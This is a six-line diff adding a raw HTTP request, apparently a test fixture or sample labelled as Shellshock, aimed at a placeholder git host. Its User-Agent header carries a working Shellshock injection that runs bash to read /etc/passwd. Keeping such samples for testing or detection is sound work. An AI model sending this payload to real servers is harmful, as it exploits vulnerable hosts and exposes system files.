@@ -1,0 +1,6 @@
+# Shellshock in a header.
+GET /alice/demo HTTP/1.1
+Host: git.example.com
+User-Agent: () { :; }; /bin/bash -c 'cat /etc/passwd'
+Accept: */*
+
